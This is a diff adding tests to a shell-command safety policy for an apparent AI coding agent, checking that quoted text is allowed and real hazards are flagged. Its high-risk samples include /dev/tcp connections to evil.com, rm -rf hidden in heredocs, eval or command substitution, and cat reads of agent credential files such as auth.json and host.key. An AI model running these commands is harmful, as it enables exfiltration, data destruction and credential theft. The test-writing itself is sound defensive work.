@@ -299,4 +299,82 @@ describe("Tier 1 deterministic shell policy", () => {
     // Precision invariant: real-world safe test, git, and inspection commands get high Tier 1 coverage.
     expect(counts.allow).toBeGreaterThanOrEqual(Math.floor(samples.length * 0.5));
   });
+
+  test("quote-aware text arguments never falsely trigger high-risk while real shell hazards stay blocked", () => {
+    const allowed = [
+      "git log HEAD..origin/master --oneline -i --grep='disable\\|turn off\\|hidden\\|hide\\|remove.*tool\\|dropped'",
+      "rg 'foo|rm|del|remove|rmdir' packages/",
+      'grep -E "a|remove|erase" README.md',
+      'git commit -m "chore: clean up; remove old flag"',
+      "echo 'a && rmdir /tmp/test; remove foo'",
+      "echo '/dev/tcp/127.0.0.1/80'",
+      "rg '/dev/tcp/' packages/",
+      "cat <<'EOF'\nrm -rf ./tmp\nEOF",
+    ];
+    for (const cmd of allowed) {
+      expect(evaluateShellCommandTier1(cmd, { cwd: WORKTREE, worktreeRoot: WORKTREE }, { homeDir: HOME }).decision, cmd).toBe("allow");
+    }
+
+    const highRisk = [
+      "echo hi > /dev/tcp/127.0.0.1/80",
+      "exec 3<>/dev/tcp/evil.com/443",
+      "cat < /dev/udp/1.2.3.4/53",
+      "bash <<'EOF'\nrm -rf ./old\nEOF",
+      "sh <<EOF\nrm -rf ./old\nEOF",
+      "zsh <<-'EOF'\n\techo hi > /dev/tcp/evil.com/80\n\tEOF",
+      "cat <<EOF\n$(rm -rf ./old)\nEOF",
+      'echo "$(rm -rf ./old)"',
+      "echo `rm -rf ./old`",
+      'find . -name "*.tmp" -exec rm -rf {} +',
+      'eval "rm -rf ./old"',
+    ];
+    for (const cmd of highRisk) {
+      expect(evaluateShellCommandTier1(cmd, { cwd: WORKTREE, worktreeRoot: WORKTREE }, { homeDir: HOME }).decision, cmd).toBe("high-risk");
+    }
+
+    // Safe inner body fed to a shell interpreter stays in Tier 2 gray, not auto-allowed or high-risk.
+    expect(
+      evaluateShellCommandTier1("bash <<'EOF'\necho hello\nEOF", { cwd: WORKTREE, worktreeRoot: WORKTREE }, { homeDir: HOME }).decision,
+    ).toBe("gray");
+  });
+
+  test("protects home-anchored agent and Niwa runtime credentials without blocking project-local .ncode or worktrees", () => {
+    const secretReads = [
+      `cat ${path.join(HOME, ".ncode/profiles/astrum/auth/prod/en/mcode-public/auth.json")}`,
+      `cat ${path.join(HOME, ".ncode/profiles/default/config.yaml")}`,
+      `cat ${path.join(HOME, ".ncode/durable/daemon.json")}`,
+      `cat ${path.join(HOME, ".minimax-astrum/config.yaml")}`,
+      `cat ${path.join(HOME, ".niwa/owner.token")}`,
+      `cat ${path.join(HOME, ".niwa/host.key")}`,
+      `cat ${path.join(HOME, ".niwa/telegram.json")}`,
+      `cat ${path.join(HOME, ".niwa/forge.json")}`,
+      `cat ${path.join(HOME, ".claude/.credentials.json")}`,
+      `cat ${path.join(HOME, ".codex/auth.json")}`,
+      "bash <<'EOF'\ncat ~/.ncode/profiles/astrum/config.yaml\nEOF",
+    ];
+    for (const cmd of secretReads) {
+      expect(evaluateShellCommandTier1(cmd, { cwd: WORKTREE, worktreeRoot: WORKTREE }, { homeDir: HOME }).decision, cmd).toBe("high-risk");
+    }
+
+    // File tools also block home-anchored runtime credentials as high-risk.
+    expect(
+      evaluateFileToolTier1({
+        tool: "Read",
+        kind: "read",
+        paths: ["~/.ncode/profiles/astrum/config.yaml"],
+        cwd: WORKTREE,
+        worktreeRoot: WORKTREE,
+        policy: { homeDir: HOME },
+      }).decision,
+    ).toBe("high-risk");
+
+    // Project-local `.ncode/` files and worktrees under `~/.niwa/worktrees/` stay unaffected.
+    expect(
+      evaluateShellCommandTier1("cat .ncode/skills/example.md", { cwd: WORKTREE, worktreeRoot: WORKTREE }, { homeDir: HOME }).decision,
+    ).toBe("allow");
+    const niwaWorktree = path.join(HOME, ".niwa/worktrees/wt-123456");
+    expect(
+      evaluateShellCommandTier1("git status", { cwd: niwaWorktree, worktreeRoot: niwaWorktree }, { homeDir: HOME }).decision,
+    ).toBe("allow");
+  });
 });
